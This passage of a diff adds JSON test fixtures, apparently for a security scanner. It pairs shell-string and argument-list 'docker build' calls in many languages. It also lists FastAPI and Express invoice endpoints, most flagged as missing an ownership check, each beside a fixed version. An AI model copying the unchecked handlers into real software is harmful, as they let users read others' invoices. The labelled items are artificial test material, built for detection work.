+    "const cp = require('child_process');\ncp.execFileSync(\"docker\", [\"build\", \"-t\", \"x\", \".\"]);\n",
+    "a.js"
+   ],
+   "py": [
+    "import subprocess\nsubprocess.run(\"docker build -t x .\", shell=True)\n",
+    "import subprocess\nsubprocess.run([\"docker\", \"build\", \"-t\", \"x\", \".\"])\n",
+    "a.py"
+   ],
+   "rb": [
+    "system(\"docker build -t x .\")\n",
+    "system(\"docker\", \"build\", \"-t\", \"x\", \".\")\n",
+    "a.rb"
+   ],
+   "php": [
+    "<?php\nshell_exec(\"docker build -t x .\");\n",
+    "<?php\nproc_open([\"docker\", \"build\", \"-t\", \"x\", \".\"], [], $p);\n",
+    "a.php"
+   ],
+   "pl": [
+    "system(\"docker build -t x .\");\n",
+    "system(\"docker\", \"build\", \"-t\", \"x\", \".\");\n",
+    "a.pl"
+   ],
+   "go": [
+    "package a\nfunc init() {\n\texec.Command(\"sh\", \"-c\", \"docker build -t x .\").Run()\n}\n",
+    "package a\nfunc init() {\n\texec.Command(\"docker\", \"build\", \"-t\", \"x\", \".\").Run()\n}\n",
+    "a.go"
+   ],
+   "rs": [
+    "fn main() {\n    Command::new(\"sh\").args([\"-c\", \"docker build -t x .\"]).status();\n}\n",
+    "fn main() {\n    Command::new(\"docker\").args([\"build\", \"-t\", \"x\", \".\"]).status();\n}\n",
+    "build.rs"
+   ],
+   "java": [
+    "class A { static { Runtime.getRuntime().exec(\"docker build -t x .\"); } }\n",
+    "class A { static { new ProcessBuilder(\"docker\", \"build\", \"-t\", \"x\", \".\").start(); } }\n",
+    "A.java"
+   ],
+   "gradle": [
+    "\"docker build -t x .\".execute()\n",
+    "[\"docker\", \"build\", \"-t\", \"x\", \".\"].execute()\n",
+    "build.gradle"
+   ],
+   "lua": [
+    "os.execute(\"docker build -t x .\")\n",
+    "vim.fn.system({\"docker\", \"build\", \"-t\", \"x\", \".\"})\n",
+    "a.lua"
+   ]
+  }
+ },
+ "lookups": [
+  [
+   "py query.get get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    s = Session(); inv = s.query(Invoice).get(invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py query.get get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    s = Session(); inv = s.query(Invoice).get(invoice_id)\n    if inv.user_id != user.id:\n        raise HTTPException(404)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py session.get get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = session.get(Invoice, invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py session.get get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = session.get(Invoice, invoice_id)\n    if not inv or inv.owner_id != user.id: raise HTTPException(404)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py filter == get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = db.query(Invoice).filter(Invoice.id == invoice_id).first()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py filter == get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = db.query(Invoice).filter(Invoice.id == invoice_id, Invoice.user_id == user.id).first()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py select get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = (await db.execute(select(Invoice).where(Invoice.id == invoice_id))).scalar_one()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py select get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = (await db.execute(select(Invoice).where(Invoice.id == invoice_id, Invoice.user_id == user.id))).scalar_one()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py select one line get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    stmt = select(Invoice).where(Invoice.id == invoice_id)\n    inv = db.scalars(stmt).first()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py select one line get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    stmt = select(Invoice).where(Invoice.id == invoice_id).where(Invoice.user_id == user.id)\n    inv = db.scalars(stmt).first()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py tortoise get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get(id=invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py tortoise get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get(id=invoice_id, user=user)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py get_or_none get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get_or_none(id=invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py get_or_none get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get_or_none(id=invoice_id, owner_id=user.id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py peewee get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = Invoice.get_by_id(invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py peewee get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = Invoice.get(Invoice.id == invoice_id, Invoice.user == user)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py peewee get get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = Invoice.get(Invoice.id == invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py peewee get get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = Invoice.get((Invoice.id == invoice_id) & (Invoice.user == user))\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py beanie get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get(invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py beanie get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.find_one(Invoice.id == invoice_id, Invoice.user_id == user.id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py mongo get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await db.invoices.find_one({'_id': ObjectId(invoice_id)})\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py mongo get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await db.invoices.find_one({'_id': ObjectId(invoice_id), 'user_id': user.id})\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py raw sql get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await db.fetchrow('SELECT * FROM invoices WHERE id = $1', invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py raw sql get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await db.fetchrow('SELECT * FROM invoices WHERE id = $1 AND user_id = $2', invoice_id, user.id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py raw sql %s get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    cur.execute('SELECT * FROM invoices WHERE id = %s', (invoice_id,)); inv = cur.fetchone()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py raw sql %s get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    cur.execute('SELECT * FROM invoices WHERE id = %s AND owner_id = %s', (invoice_id, user.id)); inv = cur.fetchone()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py annotated get",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = db.query(Invoice).get(invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py annotated get, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.get('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = db.query(Invoice).get(invoice_id)\n    if inv.user_id != user.id: raise HTTPException(403)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "js findUnique get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await prisma.invoice.findUnique({ where: { id: req.params.id } });\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js findUnique get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await prisma.invoice.findFirst({ where: { id: req.params.id, userId: req.user.id } });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js findById get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await Invoice.findById(req.params.id);\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js findById get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await Invoice.findById(req.params.id);\n  if (String(inv.userId) !== req.user.id) return res.sendStatus(404);\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js raw pg get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const { rows: [inv] } = await pool.query('SELECT * FROM invoices WHERE id = $1', [req.params.id]);\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js raw pg get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const { rows: [inv] } = await pool.query('SELECT * FROM invoices WHERE id = $1 AND user_id = $2', [req.params.id, req.user.id]);\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js raw mysql get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const [[inv]] = await db.execute('SELECT * FROM invoices WHERE id = ?', [req.params.id]);\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js raw mysql get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const [[inv]] = await db.execute('SELECT * FROM invoices WHERE id = ? AND owner_id = ?', [req.params.id, req.user.id]);\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js tagged sql get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const [inv] = await sql`SELECT * FROM invoices WHERE id = ${req.params.id}`;\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js tagged sql get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const [inv] = await sql`SELECT * FROM invoices WHERE id = ${req.params.id} AND user_id = ${req.user.id}`;\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js knex get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await knex('invoices').where({ id: req.params.id }).first();\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js knex get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await knex('invoices').where({ id: req.params.id, user_id: req.user.id }).first();\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js knex 2 get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await knex('invoices').where('id', req.params.id).first();\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js knex 2 get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await knex('invoices').where('id', req.params.id).andWhere('user_id', req.user.id).first();\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js drizzle get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const [inv] = await db.select().from(invoices).where(eq(invoices.id, req.params.id));\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js drizzle get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const [inv] = await db.select().from(invoices).where(and(eq(invoices.id, req.params.id), eq(invoices.userId, req.user.id)));\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js supabase admin get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const { data: inv } = await supabaseAdmin.from('invoices').select('*').eq('id', req.params.id).single();\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js supabase admin get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const { data: inv } = await supabaseAdmin.from('invoices').select('*').eq('id', req.params.id).eq('user_id', req.user.id).single();\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js typeorm get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await repo.findOneBy({ id: req.params.id });\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js typeorm get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await repo.findOneBy({ id: req.params.id, user: { id: req.user.id } });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js sequelize get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await Invoice.findByPk(req.params.id);\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js sequelize get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await Invoice.findOne({ where: { id: req.params.id, userId: req.user.id } });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js firestore get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = (await db.collection('invoices').doc(req.params.id).get()).data();\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js firestore get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = (await db.collection('invoices').doc(req.params.id).get()).data();\n  if (inv.ownerId !== req.user.id) return res.sendStatus(404);\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js mongo get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await db.collection('invoices').findOne({ _id: new ObjectId(req.params.id) });\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js mongo get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const inv = await db.collection('invoices').findOne({ _id: new ObjectId(req.params.id), userId: req.user.id });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "js destructured get",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const { id } = req.params;\n  const inv = await Invoice.findOne({ _id: id });\n  res.json(inv);\n});\n"
+   },
+   true
+  ],
+  [
+   "js destructured get, right",
+   {
+    "server.js": "const express = require('express');\nconst { requireAuth } = require('./auth');\nconst app = express();\napp.get('/invoices/:id', requireAuth, async (req, res) => {\n  const { id } = req.params;\n  const inv = await Invoice.findOne({ _id: id, owner: req.user._id });\n  res.json(inv);\n});\n"
+   },
+   false
+  ],
+  [
+   "py query.get delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    s = Session(); inv = s.query(Invoice).get(invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py query.get delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    s = Session(); inv = s.query(Invoice).get(invoice_id)\n    if inv.user_id != user.id:\n        raise HTTPException(404)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py session.get delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = session.get(Invoice, invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py session.get delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = session.get(Invoice, invoice_id)\n    if not inv or inv.owner_id != user.id: raise HTTPException(404)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py filter == delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = db.query(Invoice).filter(Invoice.id == invoice_id).first()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py filter == delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = db.query(Invoice).filter(Invoice.id == invoice_id, Invoice.user_id == user.id).first()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py select delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = (await db.execute(select(Invoice).where(Invoice.id == invoice_id))).scalar_one()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py select delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = (await db.execute(select(Invoice).where(Invoice.id == invoice_id, Invoice.user_id == user.id))).scalar_one()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py select one line delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    stmt = select(Invoice).where(Invoice.id == invoice_id)\n    inv = db.scalars(stmt).first()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py select one line delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    stmt = select(Invoice).where(Invoice.id == invoice_id).where(Invoice.user_id == user.id)\n    inv = db.scalars(stmt).first()\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py tortoise delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get(id=invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py tortoise delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get(id=invoice_id, user=user)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py get_or_none delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get_or_none(id=invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py get_or_none delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = await Invoice.get_or_none(id=invoice_id, owner_id=user.id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py peewee delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = Invoice.get_by_id(invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py peewee delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = Invoice.get(Invoice.id == invoice_id, Invoice.user == user)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py peewee get delete",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = Invoice.get(Invoice.id == invoice_id)\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   true
+  ],
+  [
+   "py peewee get delete, right",
+   {
+    "main.py": "from fastapi import FastAPI, Depends, HTTPException\nfrom auth import current_user\nfrom db import *\napp = FastAPI()\n@app.delete('/invoices/{invoice_id}')\nasync def one(invoice_id: int, user=Depends(current_user)):\n    inv = Invoice.get((Invoice.id == invoice_id) & (Invoice.user == user))\n    return {'amount': inv.amount, 'to': inv.address}\n"
+   },
+   false
+  ],
+  [
+   "py beanie delete",
+   {
